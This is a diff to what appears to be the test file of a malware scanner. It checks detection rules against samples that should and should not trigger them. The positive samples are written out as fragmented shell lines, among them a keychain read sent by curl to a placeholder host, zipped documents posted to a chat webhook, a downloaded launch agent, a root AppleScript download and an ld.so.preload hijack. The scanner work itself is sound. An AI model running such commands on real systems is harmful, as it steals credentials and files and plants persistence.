@@ -27,7 +27,7 @@ const CASES = {
   Keychain_Read_And_Send: { yes: [[sh('P=$(', KC, ')\ncurl ', '-d "$P" ', X)]], no: [[sh('P=$(', KC, ')\n./deploy "$P"')], [sh('curl ', '-d a=1 ', X)]] },
   Credential_Store_Collector: { yes: [[machO(['Login' + ' Data', '/Coo' + 'kies', 'logins' + '.json', 'exodus' + '.wallet'].join('\0')), 'svc']], no: [[machO(['Login' + ' Data', '/Coo' + 'kies', 'logins' + '.json'].join('\0')), 'browser-import'], [machO('exodus' + '.wallet'), 'wallet']] },
   Exfiltration_To_Chat_Bot: { yes: [[sh('zip -r a.zip docs\ncurl -F document=@a.zip ', BOT)], [sh('ditto -c -k docs a.zip\ncurl -F f=@a.zip https://dis', 'cord.com/api/webhooks/1/x')]], no: [[sh('curl -d text=done https://api.tele', 'gram.org/bot1:x/sendMessage')], [sh('zip -r a.zip docs\nscp a.zip backup:')]] },
-  Coin_Miner: { yes: [[machO(j('stra', 'tum+tcp://pool.example:3333')), 'svc'], [elf(j('xm', 'rig --donate', '-level 1')), 'kworkerd']], no: [[machO(j('uses rand', 'omx for proofs')), 'node'], [j('about stra', 'tum+tcp:// pools'), 'notes.txt']] },
+  Coin_Miner: { yes: [[machO(j('stra', 'tum+tcp://pool.example:3333')), 'svc'], [elf(j('xm', 'rig --donate', '-level 1')), 'kworkerd']], no: [[machO(j('uses rand', 'omx for proofs')), 'node'], [machO(j('stra', 'tum: tcp:// pools')), 'geology']] },
   Launch_Agent_Planted_By_Download: { yes: [[sh('curl -o a.plist ', X, '\ncp a.plist ~/Library/Launch', 'Agents/\nlaunch', 'ctl load a.plist')]], no: [[sh('cp my.plist ~/Library/Launch', 'Agents/\nlaunch', 'ctl load my.plist')], [sh('curl -o a.plist ', X)]] },
   Admin_Shell_From_AppleScript: { yes: [[j('do shell ', 'script "curl ', X, ' -o /tmp/a" with administrator ', 'privileges'), 'i.applescript']], no: [[j('do shell ', 'script "softwareupdate -l" with administrator ', 'privileges'), 'i.applescript'], [j('do shell ', 'script "curl ', X, '"'), 'i.applescript']] },
   Linux_Preload_Hijack: { yes: [[sh('echo /tmp/x.so >> /etc/ld.so', '.preload')], [sh('echo /tmp/x.so | sudo tee -a /etc/ld.so', '.preload')]], no: [[sh('cat /etc/ld.so', '.preload')], [sh('echo /opt/lib >> /etc/ld.so.conf')]] },
@@ -50,8 +50,11 @@ for (const [rule, { yes, no }] of Object.entries(CASES)) test(`${rule}: finds wh
 });
 
 test('no check exists without a test of both kinds', () => {
-  const src = ['lib/scan/engine.js', 'server.js'].map((f) => fs.readFileSync(path.join(ROOT, f), 'utf8')).join('\n');
-  const inCode = [...src.matchAll(/rule: ['`]([A-Z][A-Za-z]+(?:_[A-Za-z]+)+)['`]/g)].map((m) => m[1]);
+  const files = [...fs.readdirSync(path.join(ROOT, 'lib/scan')).filter((f) => f.endsWith('.js')).map((f) => `lib/scan/${f}`), 'server.js'];
+  const src = files.map((f) => fs.readFileSync(path.join(ROOT, f), 'utf8')).join('\n');
+  const inCode = [...src.matchAll(/\brule:\s*(['"`])([A-Z]\w+)\1/g)].map((m) => m[2]);
+  const server = fs.readFileSync(path.join(ROOT, 'test/scan-server.test.js'), 'utf8');
+  for (const r of IN_SERVER) assert.ok(server.includes(r), `${r} has no test in scan-server.test.js`);
   const all = [...new Set([...B.rules.rules.map((r) => r.name), ...inCode])].sort();
   assert.deepStrictEqual(all, [...Object.keys(CASES), ...IN_SERVER].sort());
 });
@@ -66,4 +69,15 @@ test('a file that was only checked in part says so', () => {
   assert.strictEqual(partly(nest(4), 'a.zip'), 'inside', 'too deep');
   assert.strictEqual(partly(machO('x'.repeat(5000)), 'big', { maxRules: 1000 }), 'big');
   for (const [d, n] of [[sh('true'), 'a.sh'], [zip([{ name: 'a', data: 'x' }]), 'a.zip'], [machO('x'), 'm']]) assert.strictEqual(partly(d, n), undefined, n);
+});
+
+test('archives it cannot open, and contents it cannot reach, are said', () => {
+  const partly = (data, name) => E.scanBuffer(Buffer.from(data), { name }, B).partly, pad = (s, n = 600) => Buffer.concat([Buffer.from(s, 'latin1'), Buffer.alloc(n)]);
+  const iso = Buffer.alloc(40000); iso.write('CD001', 32769);
+  for (const [d, n] of [[pad('Rar!\x1a\x07\x01\0'), 'a.rar'], [pad('\x28\xb5\x2f\xfd'), 'a.zst'], [pad('MSCF\0\0\0\0'), 'a.cab'], [pad('!<arch>\ndebian-binary   '), 'a.deb'], [pad('pbzx'), 'Payload'], [iso, 'a.iso']]) assert.strictEqual(partly(d, n), 'closed', n);
+  assert.strictEqual(partly(pad('!<arch>\n#1/20'), 'lib.a'), undefined, 'a code library is not an installer');
+  const z = zip([{ name: 'e.com', data: EICAR }]);
+  assert.strictEqual(partly(Buffer.concat([Buffer.from(sh('exit 0')), z]), 'run.sh'), 'inside', 'a zip behind a script');
+  const none = Buffer.from(z); none.writeUInt16LE(0, none.length - 12); assert.ok(found([none, 'a.zip']).includes('EICAR_Test_File'), 'a zip that says it is empty');
+  assert.strictEqual(partly(tar([{ name: 's', type: 'S', data: 'x' }]), 'a.tar'), 'inside', 'an entry of a kind it cannot read');
 });
